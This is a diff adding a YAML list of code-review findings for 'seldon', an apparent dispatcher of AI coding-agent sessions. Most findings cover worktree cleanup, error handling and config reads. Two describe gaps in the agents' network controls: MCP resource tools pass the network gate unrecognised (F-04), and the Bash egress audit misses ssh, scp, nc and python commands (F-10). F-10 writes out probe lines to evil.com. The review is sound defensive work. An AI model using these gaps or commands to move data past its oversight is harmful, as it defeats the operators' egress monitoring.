@@ -1,0 +1,211 @@
+review:
+  repo: seldon
+  task: 2026-12-04_REVIEW-012_review_1389_changed_lines_of_seldon_code_merged_since_6eb24625
+  review_file: docs/reviews/2026-12-04_REVIEW-012_review_1389_changed_lines_of_seldon_code_merged_since_6eb24625/review.md
+findings:
+- id: F-01
+  severity: major
+  verdict: CONFIRMED
+  location: seldon/commands/dispatch_worktree.py:3350
+  summary: >-
+    sweep() removes only trees whose dispatch_finished outcome is `merged`; a merge finished `parts_not_in_merge`
+    (new in SEL-111, _finish_merged_parts_missing at :2715) or `return_unfiled` writes no worktree_kept, so neither
+    sweep nor sweep_stale_kept (:3428 reads worktree_kept only) ever reaches its tree and a redrive cuts a new one:
+    the leak SEL-112 (AD-034-R54) closed reopens for every merge whose completion waits. Root cause: "this finish
+    landed on main" is defined in four places (stations.LANDED_OUTCOMES at stations.py:1382 with three outcomes,
+    optimistic.LANDED_OUTCOMES at optimistic.py:86 and completion_gate.MERGED_FINISH_OUTCOMES at :49 with two, and
+    sweep's literal "merged"), and SEL-111 updated one; no test sweeps a parts_not_in_merge tree
+  sources:
+  - part1:L2-3
+  - part1:L7-1
+  - part1:L4-1
+  class: other
+  disposition: queued
+  task: 2026-12-04_SEL-135_a_landed_merges_worktree_is_swept_and_a_failure_after_the_session_does_not_lose_its_finish
+- id: F-02
+  severity: major
+  verdict: CONFIRMED
+  location: seldon/commands/dispatch.py:3009
+  summary: >-
+    _run calls _read_egress after the session's EXIT line and before returning its code; _read_egress guards only the
+    log open (OSError, :3034), while read_events, controls.egress_outside and every _emit (store lock and append) are
+    unguarded, so any failure there raises out of _run on every launch path; in the worktree supervisor that skips
+    the session_pgid drop (dispatch_worktree.py:1068, REVIEW-003 F-05's pid-reuse guard) and finish_session, so the
+    finish is not recorded and a pass reaps the task as a dead supervisor; no test makes the audit fail
+  sources:
+  - part1:L2-2
+  - part1:L4-1
+  class: other
+  disposition: queued
+  task: 2026-12-04_SEL-135_a_landed_merges_worktree_is_swept_and_a_failure_after_the_session_does_not_lose_its_finish
+- id: F-03
+  severity: major
+  verdict: CONFIRMED
+  location: seldon/commands/dispatch_worktree.py:2806
+  summary: >-
+    _file_return_at_merge catches only RT.ReturnError around close_at_merge, but close_at_merge's _recorded_answers
+    (returns.py:943, a Neo4j read) and _close_each (graph writes) raise driver and transition errors unconverted;
+    the outer file_return_at_merge (:2785) turns any Exception into a `return_unfiled` refusal, so a transient graph
+    error during the closing blocks a merged task "return could not be read or written" although its return is filed,
+    contrary to the comment at :2803 ("a closing that fails does not undo a filed return")
+  sources:
+  - part1:L2-1
+  - part1:L4-1
+  class: other
+  disposition: queued
+  task: 2026-12-04_SEL-135_a_landed_merges_worktree_is_swept_and_a_failure_after_the_session_does_not_lose_its_finish
+- id: F-04
+  severity: major
+  verdict: CONFIRMED
+  location: seldon/core/controls.py:929
+  summary: >-
+    network_refusal recognises MCP only by the `mcp__<server>__<tool>` name (mcp_server, :922), so Claude Code's
+    ReadMcpResourceTool and ListMcpResourcesTool, which reach an MCP server named in tool_input["server"], are
+    admitted under a `none` header (probe 2026-12-04, network_refusal(..., []) is None for both); the planted
+    controls (_NETWORK_PLANTS) carry no plant for them, so the controls report the gate whole
+  sources:
+  - part1:L1-2
+  - part1:L4-1
+  class: other
+  disposition: queued
+  task: 2026-12-04_SEL-136_the_network_header_holds_the_mcp_resource_tools
+- id: F-05
+  severity: major
+  verdict: CONFIRMED
+  location: seldon/commands/dispatch.py:1908
+  summary: >-
+    A held pass (max_parallel above 1, opt-in not counting) now launches through the worktree supervisor at one lane
+    even when the hold is `stations` (the worktree station not live), where it refused before; nothing in _pass
+    falls back to the serial path for that hold
+  sources:
+  - part1:L1-1
+  class: other
+  disposition: rejected
+  evidence: >-
+    The behaviour is the accepted decision. AD-037-R9 as amended 2026-12-03 (docs/decisions/register/00506_seldon-ad-037-r9_amend.yaml)
+    says a pass whose opt-in does not count, naming "a station not live" among the causes, "is not refused: it runs
+    at one lane, classifying and reaping the worktree tasks already in flight and launching at most one". Changing it
+    is a new decision, which this task may not make. The worktree station is also live by code today
+    (stations_live() all True, the reviewer's own probe; SUPERVISOR_INSPECTOR is bound at module load).
+- id: F-06
+  severity: minor
+  verdict: CONFIRMED
+  location: seldon/commands/dispatch_worktree.py:3474
+  summary: >-
+    For an ended task's kept tree the only guard on its branch is `git branch -d`, whose rule (git-branch(1)) is
+    merged into its upstream, or into HEAD when it has none, not merged into main as the docstring says; with the
+    primary checkout's HEAD off main, or an upstream set, -d can delete a branch main does not contain, and the dry run
+    (commits_beyond_main) then predicts a different outcome
+  sources:
+  - part1:L2-4
+  class: other
+  disposition: wont_fix
+  evidence: >-
+    recorded below the work bar (DN-016): no commit is lost, since -d deletes only a branch whose commits another ref
+    (HEAD's branch or the upstream) still holds, so this is not data_loss; the primary checkout's HEAD is main in
+    every dispatched pass, and no failing test shows a divergence
+- id: F-07
+  severity: minor
+  verdict: CONFIRMED
+  location: seldon/core/stations.py:1437
+  summary: >-
+    parts_in_merge counts an earlier launch's part_complete when contained(branch) holds; a kept branch that carries
+    no commit beyond its base is trivially contained in main, so a Part recorded on a kept round that committed
+    nothing counts toward the merge
+  sources:
+  - part1:L2-5
+  class: other
+  disposition: wont_fix
+  evidence: >-
+    recorded below the work bar (DN-016): a Part whose round committed nothing has no work for main to lack; the
+    case needs a Part marked complete with no commit, and no failing test shows it
+- id: F-08
+  severity: minor
+  verdict: CONFIRMED
+  location: seldon/commands/dispatch_worktree.py:3276
+  summary: >-
+    _live_trees skips a lease this process holds entirely, including the process-group probes, so a tree whose
+    lease this process holds is never protected by its recorded pgid or session_pgid
+  sources:
+  - part1:L2-6
+  class: other
+  disposition: rejected
+  evidence: >-
+    The skip is required, and the probe the reviewer would restore would always say alive. This process's own lease
+    records `pgid: os.getpgrp()` (dispatch_worktree.py:1006), its own group. Probing it would keep every tree after
+    its own merge. `session_pgid` is dropped at dispatch_worktree.py:1068, before finish_session runs
+    sweep_after_merge, so it has nothing left to protect. The docstring at :3270 says so.
+- id: F-09
+  severity: minor
+  verdict: CONFIRMED
+  location: seldon/core/dispatch.py:272
+  summary: >-
+    The Network header's host grammar (_HOSTNAME_RE, RFC 1123) admits no `_`, so a plugin or claude.ai connector
+    MCP server (e.g. plugin_wintermute_wintermute) can never be allowed, and local stdio MCP servers, which are not
+    egress, are refused under `none` like remote ones
+  sources:
+  - part1:L1-3
+  class: other
+  disposition: wont_fix
+  evidence: >-
+    recorded below the work bar (DN-016): it fails closed (refuses, never admits); a server-name grammar or a
+    local-server allow-list is a new decision on the Network header (AD-038-R44 as amended), not a defect
+- id: F-10
+  severity: minor
+  verdict: CONFIRMED
+  location: seldon/core/controls.py:1088
+  summary: >-
+    The Bash egress audit (egress_outside) misses ssh, scp (outside git), nc, rsync and interpreter strings
+    (probe 2026-12-04, `ssh git@evil.com`, `scp f user@evil.com:/tmp`, `nc evil.com 80` and a python -c urlopen all
+    give []), so silence reads as clean
+  sources:
+  - part1:L3-1
+  class: other
+  disposition: wont_fix
+  evidence: >-
+    recorded below the work bar (DN-016): the audit is stated as "an audit after the fact, not a hold"
+    (seldon/core/controls.py:115; AD-038 ADDENDUM 24, SEL-115 Part B). The root fix is an OS-level egress control,
+    which is a new decision. A word list cannot be made whole
+- id: F-11
+  severity: minor
+  verdict: PLAUSIBLE
+  location: seldon/commands/dispatch.py:3137
+  summary: >-
+    dispatch_launched.ceiling_absent is worked out from c4's declared_tokens, while the stop gate and inspector read
+    spend_tokens over the Spend header (stations.py:1775), so the two records can disagree about one launch
+  sources:
+  - part1:L5-1
+  class: other
+  disposition: wont_fix
+  evidence: >-
+    recorded below the work bar (DN-016): both readings come from the same Spend header today and no failing test
+    shows them disagree
+- id: F-12
+  severity: minor
+  verdict: CONFIRMED
+  location: seldon/core/returns.py:887
+  summary: >-
+    work_on_main reads dispatch.branch with its own "main" default instead of D.load_dispatch_config (the same pattern
+    is already at :798), a second reading of the key
+  sources:
+  - part1:L8-1
+  class: other
+  disposition: wont_fix
+  evidence: >-
+    recorded below the work bar (DN-016): load_dispatch_config has no default (dispatch.branch is a required key,
+    seldon/core/dispatch.py:1149), so in a dispatching project both read the same configured value; only a project
+    with no dispatch block gets "main" here, where there is no dispatcher branch to disagree with. No failing test
+    shows a difference
+- id: F-13
+  severity: note
+  verdict: CONFIRMED
+  location: seldon/commands/dispatch_worktree.py:3303
+  summary: >-
+    _tree_reading re-parses `git status --porcelain -z` inline beside WT.dirty_paths, running git status twice per
+    tree
+  sources:
+  - part1:L7-2
+  class: other
+  disposition: wont_fix
+  evidence: >-
+    recorded below the work bar (DN-016): a duplicated parse with the same result, no behaviour shown wrong by a test
